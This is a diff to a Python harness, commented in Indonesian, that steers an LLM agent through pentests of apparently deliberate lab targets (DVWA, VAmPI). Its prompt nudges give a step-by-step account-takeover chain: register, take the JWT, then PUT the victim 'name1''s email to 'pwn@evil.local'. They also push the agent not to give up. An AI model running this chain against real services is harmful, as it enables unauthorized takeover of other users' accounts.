@@ -109,8 +109,16 @@ def _dvwa_login():
 def fix_url(u):
     if not isinstance(u, str): return u
     u = u.strip()
-    u = re.sub(r"^(https?):\s+", r"\1://", u)
-    u = re.sub(r"^(https?):/([^/])", r"\1://\2", u)
+    u = re.sub(r"^(https?):\s+", r"\1://", u)       # "http: //x" -> "http://x"
+    u = re.sub(r"^(https?):/([^/])", r"\1://\2", u) # "http:/x" -> "http://x"
+    u = re.sub(r"^(https?):([^/])", r"\1://\2", u)  # "http:localhost" -> "http://localhost"
+    # "/localhost:5000/..." atau "//localhost:5000/..." (skema hilang) -> tambah http://
+    m = re.match(r"^/{1,2}(localhost|127\.0\.0\.1)(:\d+)?(/.*)?$", u)
+    if m:
+        u = "http://" + m.group(1) + (m.group(2) or "") + (m.group(3) or "")
+    # "localhost:5000/..." tanpa skema sama sekali
+    if re.match(r"^(localhost|127\.0\.0\.1)(:\d+)?/", u):
+        u = "http://" + u
     return u
 
 def _get(url, **kw):
@@ -697,7 +705,7 @@ def _start_hint(target):
 def run_episode(target, ep_id):
     messages = [{"role": "system", "content": SYSTEM},
                 {"role": "user", "content": "Authorized lab target URL: %s\nBegin. One JSON object.%s" % (target, _start_hint(target))}]
-    history = []; attempts = []; seen_calls = {}; forced = False; pushed = [False]; chain_nudged = [False]
+    history = []; attempts = []; seen_calls = {}; forced = False; pushed = [False]; chain_nudged = [False]; chain_pushed = [False]
 
     def force_conclude(tag):
         messages.append({"role": "user", "content": "Stop. Based ONLY on the tool outputs above, respond now with EXACTLY {\"done\":true,\"verdict\":\"vulnerable|not_confirmed\",\"vuln_class\":...,\"evidence\":<exact tool output string you actually saw>,\"analysis\":...}. Do not invent results. If no tool output proves a bug, verdict is 'not_confirmed'."})
@@ -707,6 +715,15 @@ def run_episode(target, ep_id):
             return
         fobj = extract_json(r2)
         if fobj:
+            # force conclude harus bener-bener conclude: kalau model malah balik tool-call / verdict invalid,
+            # paksa jadi not_confirmed (anti verdict kosong/MISSING).
+            if fobj.get("verdict") not in ("vulnerable", "not_confirmed"):
+                has_flag = _history_has_flag(history)
+                fobj = {"thought": fobj.get("thought", ""), "done": True,
+                        "verdict": "vulnerable" if has_flag else "not_confirmed",
+                        "vuln_class": fobj.get("vuln_class", "") or ("" if not has_flag else "unknown"),
+                        "evidence": fobj.get("evidence", ""), "analysis": fobj.get("analysis", ""),
+                        "_coerced_forced": True}
             # verdict-gate juga saat force: vulnerable tanpa flag true -> paksa not_confirmed
             if fobj.get("verdict") == "vulnerable" and not _history_has_flag(history):
                 fobj["verdict"] = "not_confirmed"
@@ -728,6 +745,16 @@ def run_episode(target, ep_id):
         if not obj:
             forced = True; force_conclude("parsefail"); break
         if obj.get("done"):
+            # FIX GLITCH verdict kosong/invalid: normalisasi -> not_confirmed (sekali minta ulang)
+            if obj.get("verdict") not in ("vulnerable", "not_confirmed"):
+                if not obj.get("_fixverdict"):
+                    obj["_fixverdict"] = True
+                    messages.append({"role": "assistant", "content": json.dumps(obj)})
+                    messages.append({"role": "user", "content":
+                        "[GUARD] Your 'verdict' must be EXACTLY \"vulnerable\" or \"not_confirmed\" (a non-empty string). "
+                        "Re-emit the SAME conclusion with a valid verdict. One JSON object."})
+                    continue
+                obj["verdict"] = "not_confirmed"  # fallback kalau masih ngaco
             # VERDICT-GATE anti-false-positive: vulnerable wajib didukung flag true di tool output
             if (obj.get("verdict") == "vulnerable") and not _history_has_flag(history) and not obj.get("_regated"):
                 obj["_regated"] = True
@@ -736,6 +763,19 @@ def run_episode(target, ep_id):
                     "[GUARD] You said 'vulnerable' but NO tool output in this session contains a *_confirmed/sql_error_signature flag set to true. "
                     "An HTTP 200/500, a status code, or a reflection is NOT proof. Either run a test_* tool that returns a true flag now, "
                     "or conclude verdict=\"not_confirmed\". Respond with ONE JSON object."})
+                continue
+            # CHAIN PERSISTENCE: target chain (VAmPI user resource), belum ada flag, belum selesai chain -> dorong lanjut
+            if (obj.get("verdict") == "not_confirmed" and not chain_pushed[0] and not _history_has_flag(history)
+                    and ":5000" in str(target) and re.search(r"/users/v1/(name|admin)", str(target))
+                    and step < MAX_STEPS - 2):
+                chain_pushed[0] = True
+                allres = " ".join(str(h.get("result", "")) for h in history)
+                tokm = re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,})", allres)
+                msgc = ("[CHAIN] Don't give up — finish the chain. You have a token (%s): now http PUT %s/users/v1/name1/email "
+                        "headers={\"Authorization\":\"Bearer %s\"} json={\"email\":\"pwn@evil.local\"} actor=\"atk\" victim=\"name1\"." % (tokm.group(1)[:20], VAMPI, tokm.group(1))) if tokm else (
+                        "[CHAIN] Don't give up — do the chain: http POST %s/users/v1/register then /login to get a token, then PUT name1's email with it. Use FULL urls." % VAMPI)
+                messages.append({"role": "assistant", "content": json.dumps(obj)})
+                messages.append({"role": "user", "content": msgc + " One JSON object."})
                 continue
             # NUDGE PERSISTENCE (agresif): mau nyerah not_confirmed, tapi belum ada flag true DAN
             # belum coba vektor exploit tajam yang relevan -> dorong SEKALI coba dulu (anti nyerah dini).
@@ -777,16 +817,24 @@ def run_episode(target, ep_id):
                       "You may CONCLUDE verdict=\"vulnerable\" now and quote this exact line as evidence. "
                       "A confirmed flag stays valid even if later tests return false." % _ff)
         if repeated: nudge += "\n\n[GUARD] That exact call was REFUSED (duplicate). Change approach completely or conclude."
-        # NUDGE CHAIN: model nyerang resource user VAmPI (PUT/DELETE/GET name1/2) tanpa token -> tuntun alur chain
-        _has_token = bool(re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.|auth_token)",
-                                    " ".join(str(h.get("result", "")) for h in history)))
-        if (":5000" in str(targs.get("url", "")) and re.search(r"/users/v1/(name|admin)", str(targs.get("url", "")))
-                and tname in ("http", "test_idor") and not _has_token and not chain_nudged[0]):
-            chain_nudged[0] = True
-            nudge += ("\n\n[CHAIN] To attack another user's object you need a token FIRST. Do this chain: "
-                      "1) http POST /users/v1/register {\"username\":\"atk\",\"password\":\"Passw0rd!1\",\"email\":\"atk@t.local\"} "
-                      "2) http POST /users/v1/login {\"username\":\"atk\",\"password\":\"Passw0rd!1\"} -> copy the auth_token "
-                      "3) http PUT /users/v1/name1/email with headers {\"Authorization\":\"Bearer <that token>\"}, json {\"email\":\"pwn@evil.local\"}, actor=\"atk\", victim=\"name1\" -> broken_object_auth_confirmed.")
+        # NUDGE CHAIN (step-aware, persisten): tuntun alur register->login->attack sampai dapat broken_object_auth.
+        # Pakai URL ABSOLUT lengkap biar model nggak nulis URL rusak (http:/localhost).
+        if ":5000" in str(target) and re.search(r"/users/v1/(name|admin)", str(target)) and not _history_has_flag(history):
+            allres = " ".join(str(h.get("result", "")) for h in history)
+            tokm = re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,})", allres)
+            did_register = "register" in json.dumps([h.get("args") for h in history])
+            if tokm:
+                # sudah punya token -> dorong PUT korban
+                nudge += ("\n\n[CHAIN] You HAVE a token now. Final step: call http PUT %s/users/v1/name1/email "
+                          "with args headers={\"Authorization\":\"Bearer %s\"}, json={\"email\":\"pwn@evil.local\"}, "
+                          "actor=\"atk\", victim=\"name1\". This proves broken_object_auth_confirmed. Use the FULL url exactly." % (VAMPI, tokm.group(1)))
+            elif did_register:
+                nudge += ("\n\n[CHAIN] You registered. Now LOGIN to get the token: http POST %s/users/v1/login "
+                          "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\"}. Read auth_token from the result, then attack name1." % VAMPI)
+            else:
+                nudge += ("\n\n[CHAIN] Attacking another user needs a token first. Step 1: http POST %s/users/v1/register "
+                          "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\",\"email\":\"atk@t.local\"}. "
+                          "Then login, then PUT name1's email with that token. Use FULL urls like %s/users/v1/... (never /localhost)." % (VAMPI, VAMPI))
         if stuck >= 3: nudge += "\n\n[GUARD] You are stuck repeating vectors. CONCLUDE NOW based on evidence so far."
         if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, http, fuzz, run_code."
         if step >= MAX_STEPS - 1: nudge += "\n\n[GUARD] Almost out of steps. CONCLUDE NOW."
